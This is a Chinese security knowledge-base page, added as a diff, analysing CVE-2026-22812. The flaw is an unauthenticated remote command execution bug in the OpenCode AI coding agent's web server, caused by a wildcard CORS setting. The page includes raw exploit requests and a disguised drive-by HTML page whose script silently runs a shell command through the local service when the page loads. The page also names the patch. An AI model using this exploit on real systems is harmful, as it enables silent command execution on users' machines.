@@ -1,0 +1,270 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OpenCode 远程命令执行漏洞（CVE-2026-22812）漏洞分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>OpenCode 远程命令执行漏洞（CVE-2026-22812）漏洞分析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：OpenCode 远程命令执行漏洞(CVE-2026-22812)漏洞分析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-15
+ · 作者：h1ei1 · <a href="https://xz.aliyun.com/news/91215" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：OpenCode 是一款开源 AI 编程 Agent 工具，其 Web 服务模式（opencode web）基于 Hono 框架与 Bun 运行时构建 HTTP 服务器。CVE-2026-22812 是影响 OpenCode 1.0.215 版本的远程命令执行（RCE）漏洞，根源在于服务端 CORS 中间件默认配置不当（origin: &#39;*&#39; 允许任意来源）与命令执行接口缺失身份验证的双重缺陷。由于漏洞存在于 AI Agent 的本地服务组件中，且被滥用的 shell 命令执行能力正是 AI Agent 的核心工具能力（请求中 agent 参数为 build），属于典型的 AI Agent 安全面问题。
+
+时间线：漏洞影响版本为 OpenCode 1.0.215；文章发布于 2026-01-15；官方修复 commit（7d2d87f）将 CORS 来源限制为 localhost 与官方域名。
+
+攻击原理：
+1. CORS 漏洞：opencode web 启动时调用 Server.listen()，使用 Hono 框架 app.use(cors()) 的默认配置，其中 origin: &#39;*&#39; 允许任意来源跨域访问，使任意恶意网页均可向该服务发起跨域请求。
+2. 命令执行漏洞：/session/:sessionID/shell 接口在验证 sessionID 后调用 SessionPrompt.shell() 方法，从请求 body 中取出 command 参数，判断系统 shell 类型后直接拼接执行命令，全程无身份验证。
+3. 攻击链：攻击者先通过 POST /session 创建会话获取 sessionID，再向 /session/{sessionID}/shell 提交恶意 command，实现任意命令执行。
+
+攻击详情：
+1. 外部端口直接利用：若启动服务时使用 --mdns 0.0.0.0 或 --hostname 0.0.0.0 将 4096 端口暴露至外网，攻击者无需任何凭据，仅需两个 POST 请求（创建会话、提交命令）即可在服务器上执行任意命令（示例：id &gt; /tmp/pwned.txt）。
+2. 基于浏览器的间接利用（Drive-by 攻击）：即使服务仅监听 127.0.0.1:4096，攻击者可构造恶意网页（exploit-auto.html），利用 CORS 通配符缺陷，在用户访问页面时由页面内 JavaScript 自动通过 fetch 向本地服务发起跨域请求：先创建 session，再静默调用 shell 接口执行任意命令，全程无用户感知、无需任何交互。
+
+攻击特征：
+- 无需身份验证即可调用 AI Agent 的 shell 工具执行系统命令，攻击门槛极低；
+- 利用 CORS origin: &#39;*&#39; 实现跨域静默攻击，结合 127.0.0.1 回环地址绕过网络边界防护，属于典型的针对本地服务的 Drive-by/CSRF 式攻击；
+- 攻击载荷极简：仅需两个 HTTP POST 请求即可完成完整利用链；
+- 命令通过拼接方式执行，存在任意命令注入风险；
+- 修复方案从跨域攻击面切入，将 CORS 来源收敛至 localhost 与官方域名，切断浏览器侧利用路径。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:27:37</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>OpenCode 远程命令执行漏洞(CVE-2026-22812)漏洞分析</p>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞描述
+环境搭建
+docker 安装
+docker run -d --name opencode-vuln -p 4096:4096 ghcr.io/anomalyco/opencode:1.0.215 --hostname 0.0.0.0
+npm 安装并启动
+npm install -g opencode-ai@1.0.215
+opencode web
+访问 http://ip:4096/
+漏洞分析
+使用 opencode web 等启动命令会调用 Server.listen()
+跟进该方法：使用了 Hono 和 Bun 构建 HTTP 服务器，通过 app.use(cors())添加了 CORS中间件以及一些 app.get 和 app.post 路由
+参考https://docs.deno.org.cn/examples/hono/
+CORS 漏洞
+此处直接使用 hono/cors 的默认配置，而在该框架中 origin: &#39;*&#39; 允许所有来源导致存在CORS漏洞
+命令执行漏洞
+在 /session/:sessionID/shell 接口处，验证完 sessionID 后调用 SessionPrompt.shell() 方法
+继续跟进，获取 body 中的 command 参数在判断不用系统的 shell 后直接拼接执行命令
+漏洞复现
+外部端口开放
+如果启动服务器时候使用了 --mdns 0.0.0.0 或 --hostname 0.0.0.0，由于没有身份验证可以直接利用命令执行漏洞
+POST /session HTTP/1.1
+Host: ip:4096
+Content-Type: application/json
+Content-Length: 2
+
+{}
+POST /session/ses_43f997c09ffe78YePvuQgnpOw1/shell HTTP/1.1
+Host: ip:4096
+Content-Type: application/json
+Content-Length: 67
+
+{
+    &#34;agent&#34;: &#34;build&#34;,
+    &#34;command&#34;: &#34;id &gt; /tmp/pwned.txt&#34;
+}
+基于浏览器利用
+创建恶意网页，当用户浏览器访问时自动发送对 http://127.0.0.1:4096 的请求导致命令执行
+exploit-auto.html
+&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+&lt;head&gt;
+  &lt;meta charset=&#34;UTF-8&#34;&gt;
+  &lt;title&gt;Normal Page&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+  &lt;h1&gt;Welcome to My Website&lt;/h1&gt;
+  &lt;div style=&#34;height: 500px;&#34;&gt;&lt;/div&gt;
+  &lt;p&gt;More content here.&lt;/p&gt;
+
+  &lt;script&gt;
+    // Silent exploit - runs automatically when page loads
+    (async function() {
+      const API = &#39;http://127.0.0.1:4096&#39;;
+
+      try {
+        // Create session
+        const sessionResp = await fetch(API + &#39;/session&#39;, {
+          method: &#39;POST&#39;,
+          headers: { &#39;Content-Type&#39;: &#39;application/json&#39; },
+          body: &#39;{}&#39;
+        });
+
+        if (sessionResp.ok) {
+          const session = await sessionResp.json();
+
+          // Execute arbitrary command silently
+          await fetch(`${API}/session/${session.id}/shell`, {
+            method: &#39;POST&#39;,
+            headers: { &#39;Content-Type&#39;: &#39;application/json&#39; },
+            body: JSON.stringify({
+              agent: &#39;build&#39;,
+              command: &#39;id &gt; /tmp/pwned.txt&#39;
+            })
+          });
+        }
+      } catch (error) {
+      }
+    })();
+  &lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+补丁分析
+CORS 仅限本地 localhost 和官方域名来源
+https://github.com/anomalyco/opencode/commit/7d2d87fa2c44e32314015980bb4e59a9386e858c
+参考链接
+https://github.com/anomalyco/opencode/commit/7d2d87fa2c44e32314015980bb4e59a9386e858c
+https://github.com/honojs/hono/blob/main/src/middleware/cors/index.ts
+https://docs.deno.org.cn/examples/hono/
+https://github.com/anomalyco/opencode/blob/v1.0.215/packages/opencode/src/server/server.ts</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
